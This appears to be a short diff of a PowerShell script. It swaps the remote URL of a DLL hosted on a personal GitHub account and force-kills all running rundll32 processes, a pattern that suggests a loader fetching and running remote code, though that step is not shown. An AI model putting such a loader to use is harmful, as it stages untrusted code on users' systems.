@@ -1,4 +1,4 @@
-$DLL_URL = "https://raw.githubusercontent.com/broodeikoo-dev/polina/main/love-polina.dll"
+$DLL_URL = "https://raw.githubusercontent.com/broodeikoo-dev/OOOHHHMYGOOOOODD/main/8jdd23.dll"
 
 Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 
